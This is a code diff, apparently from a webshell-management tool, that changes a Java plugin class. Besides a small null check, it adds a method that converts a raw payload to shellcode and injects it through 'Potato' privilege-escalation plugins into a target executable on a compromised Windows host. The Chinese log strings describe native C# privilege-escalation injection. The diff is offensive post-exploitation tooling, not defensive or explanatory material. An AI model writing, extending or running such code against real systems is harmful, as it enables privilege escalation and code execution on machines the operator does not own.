@@ -173,6 +173,9 @@ public class TH_TOOLS extends shells.plugins.generic.TH_TOOLS {
 
     public boolean loadPlugin(String PluginName) {
         PluginInfo pluginInfos = this.SearchPluginByName(PluginName);
+        if (pluginInfos == null) {
+            return false;
+        }
         Boolean PluginLoadState = pluginInfos.getLoadState();
         if (!PluginLoadState) {
             try {
@@ -331,6 +334,22 @@ public class TH_TOOLS extends shells.plugins.generic.TH_TOOLS {
             parameter.add("clsid", "4991D34B-80A1-4291-83B6-3328366B9097");
         }
         return payload.evalFunc(moduleName, "run", parameter);
+    }
+
+    @Override
+    protected byte[] invokeElevatedShellcodePlugin(String plugin, String targetExe, byte[] rawPayloadBytes,
+                                                   java.io.PrintStream ps, StringBuilder log,
+                                                   java.util.function.BiConsumer<Integer, String> progressSink) throws Exception {
+        if ("McpManagementPotato".equals(plugin)) {
+            return super.invokeElevatedShellcodePlugin(plugin, targetExe, rawPayloadBytes, ps, log, progressSink);
+        }
+        byte[] shellcode = convertPayloadToShellcode(rawPayloadBytes, "", true, ps);
+        if (Thread.currentThread().isInterrupted()) {
+            throw new InterruptedException("任务已取消");
+        }
+        log.append(String.format("[INFO] 正在通过 %s.Run (C# 原生提权注入) 执行目标 %s ...\n", plugin, targetExe));
+        emitThProgress(progressSink, 55, log.toString());
+        return invokePotato(this.shellEntity, plugin, targetExe, shellcode, 7000);
     }
 
     /** 取返回文本里第一条非空行（最多 160 字符），用于日志定位 potato 失败原因。 */
